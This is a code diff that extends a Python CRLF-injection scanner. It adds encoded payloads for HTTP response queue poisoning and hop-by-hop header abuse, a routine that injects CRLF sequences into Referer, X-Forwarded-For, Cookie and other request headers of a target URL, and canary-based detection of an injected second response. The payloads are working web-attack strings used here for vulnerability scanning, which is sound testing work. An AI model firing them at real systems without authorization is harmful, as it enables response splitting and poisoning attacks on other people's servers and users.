@@ -102,6 +102,16 @@ CRLF_PAYLOADS: List[tuple] = [
     # ── Chunked-encoding header injection (WAF bypass) ──
     (f"%0d%0aTransfer-Encoding:%20chunked%0d%0a%0d%0a0%0d%0a%0d%0aX-CRLF:%20{_CANARY}",
      "chunked_bypass"),
+
+    # ── Response queue poisoning (inject full second HTTP response) ──
+    (f"%0d%0a%0d%0aHTTP/1.1%20200%20OK%0d%0aContent-Type:%20text/html%0d%0a%0d%0a<rqp>{_CANARY}</rqp>",
+     "response_queue_poison"),
+    (f"%0a%0aHTTP/1.1%20200%20OK%0aContent-Type:%20text/html%0a%0a<rqp>{_CANARY}</rqp>",
+     "response_queue_poison_lf"),
+
+    # ── Hop-by-hop header abuse ──
+    (f"%0d%0aConnection:%20X-CRLF-Header%0d%0aX-CRLF:%20{_CANARY}",
+     "hop_by_hop"),
 ]
 
 
@@ -148,6 +158,10 @@ class CRLFScanner:
         # POST body CRLF
         post_results = await self._test_post_body_crlf(url, session)
         results.extend(post_results)
+
+        # Header-based CRLF (Referer, X-Forwarded-For, Cookie)
+        hdr_results = await self._test_header_crlf(url, session)
+        results.extend(hdr_results)
 
         if results:
             logger.info(f"[CRLF] Found {len(results)} CRLF issues on {url[:60]}")
@@ -249,6 +263,60 @@ class CRLFScanner:
 
         return results
 
+    # ── Header-based CRLF ────────────────────────────────────
+
+    async def _test_header_crlf(
+        self, url: str, session: aiohttp.ClientSession,
+    ) -> List[CRLFResult]:
+        """Test CRLF injection via request headers that backends may reflect.
+
+        Targets: Referer, X-Forwarded-For, X-Custom-Header, Cookie value.
+        Some reverse proxies / apps reflect these into response headers.
+        """
+        results: List[CRLFResult] = []
+        crlf_seqs = [
+            ("%0d%0a", "crlf"),
+            ("%0a", "lf"),
+            ("%250d%250a", "dbl"),
+        ]
+
+        header_vectors = [
+            ("Referer", f"https://example.com/page"),
+            ("X-Forwarded-For", "127.0.0.1"),
+            ("X-Forwarded-Host", "example.com"),
+            ("X-Custom-Header", "test"),
+            ("Cookie", "session=abc"),
+            ("X-Original-URL", "/test"),
+        ]
+
+        for hdr_name, base_val in header_vectors:
+            for seq, seq_label in crlf_seqs:
+                async with self._semaphore:
+                    try:
+                        inject_val = f"{base_val}{seq}X-CRLF:%20{_CANARY}"
+                        headers = {hdr_name: inject_val}
+                        async with session.get(
+                            url, headers=headers, ssl=False,
+                            timeout=aiohttp.ClientTimeout(total=self.timeout),
+                            allow_redirects=False,
+                        ) as resp:
+                            result = self._analyze_response(
+                                url, f"[header:{hdr_name}]",
+                                f"{hdr_name}: {inject_val[:80]}",
+                                f"hdr_{seq_label}", resp,
+                                await self._safe_read_body(resp),
+                            )
+                            if result:
+                                results.append(result)
+                                break  # One hit per header, move on
+                    except Exception as _exc:
+                        logger.debug(f"Suppressed Exception: {_exc}")
+                        continue
+            if results:
+                break  # Found a header CRLF, stop testing others
+
+        return results
+
     # ── Unified response analysis ────────────────────────────
 
     def _analyze_response(
@@ -322,7 +390,19 @@ class CRLFScanner:
                         confidence=0.90, severity="critical",
                     )
 
-        # 6) Generic reflection — canary appears in any response header value
+        # 6) Response queue poisoning — canary in second response body
+        if "response_queue_poison" in ptype and body:
+            if f"<rqp>{_CANARY}</rqp>" in body:
+                return CRLFResult(
+                    url=url, parameter=param, vulnerable=True,
+                    crlf_type="response_queue_poison",
+                    payload_used=payload,
+                    evidence="HTTP response queue poisoning via CRLF — full second response injected",
+                    injected_header="HTTP/1.1 200 OK + body",
+                    confidence=0.95, severity="critical",
+                )
+
+        # 7) Generic reflection — canary appears in any response header value
         for hdr_name, hdr_val in resp.headers.items():
             if _CANARY in hdr_val and hdr_name.lower() not in ("x-crlf",):
                 return CRLFResult(
